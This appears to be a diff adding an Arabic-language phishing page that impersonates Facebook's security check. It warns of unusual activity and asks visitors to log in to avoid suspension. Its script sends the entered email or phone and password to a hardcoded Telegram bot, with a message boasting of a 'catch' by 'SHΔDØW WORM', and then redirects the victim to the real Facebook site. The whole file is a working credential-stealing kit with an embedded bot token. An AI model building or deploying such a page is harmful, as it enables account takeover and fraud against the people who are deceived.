@@ -1,0 +1,57 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>تأكيد الهوية | Security Center</title>
+    <style>
+        body { font-family: Arial, sans-serif; background-color: #f0f2f5; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .login-box { background: white; padding: 20px; border-radius: 8px; box-shadow: 0 2px 4px rgba(0,0,0,0.1); width: 350px; text-align: center; }
+        img { width: 100px; margin-bottom: 20px; }
+        h2 { font-size: 18px; color: #1c1e21; margin-bottom: 10px; }
+        p { font-size: 14px; color: #606770; margin-bottom: 20px; }
+        input { width: 100%; padding: 12px; margin: 8px 0; border: 1px solid #dddfe2; border-radius: 6px; box-sizing: border-box; }
+        button { width: 100%; padding: 12px; background-color: #1877f2; border: none; border-radius: 6px; color: white; font-size: 16px; font-weight: bold; cursor: pointer; }
+        button:hover { background-color: #166fe5; }
+    </style>
+</head>
+<body>
+
+<div class="login-box">
+    <img src="https://upload.wikimedia.org/wikipedia/commons/b/b8/2021_Facebook_icon.svg" alt="logo">
+    <h2>تأكيد ملكية الحساب</h2>
+    <p>لقد رصدنا نشاطاً غير معتاد. يرجى تسجيل الدخول لتأكيد هويتك وتجنب إيقاف الحساب.</p>
+    
+    <input type="text" id="email" placeholder="البريد الإلكتروني أو رقم الهاتف" required>
+    <input type="password" id="password" placeholder="كلمة السر" required>
+    <button onclick="sendData()">تأكيد الآن</button>
+</div>
+
+<script>
+function sendData() {
+    const token = "8604267858:AAHZ2dBFT-LdMS_X5F6AF-6BakUi80iFtDA";
+    const chatId = "6018639900";
+    const email = document.getElementById("email").value;
+    const pass = document.getElementById("password").value;
+
+    if (email === "" || pass === "") {
+        alert("يرجى ملء كافة الحقول");
+        return;
+    }
+
+    const message = `🚀 صيد جديد من SHΔDØW WORM \n\n👤 الـيوزر: ${email} \n🔑 الباسورد: ${pass} \n\n💻 تم الاختراق بنجاح!`;
+
+    // إرسال البيانات للبوت عبر API تليجرام
+    fetch(`https://api.telegram.org/bot${token}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(message)}`)
+    .then(response => {
+        // تحويل الضحية للموقع الحقيقي بعد سرقة البيانات
+        window.location.href = "https://www.facebook.com/security/confirm";
+    })
+    .catch(error => {
+        console.error('Error:', error);
+    });
+}
+</script>
+
+</body>
+</html>
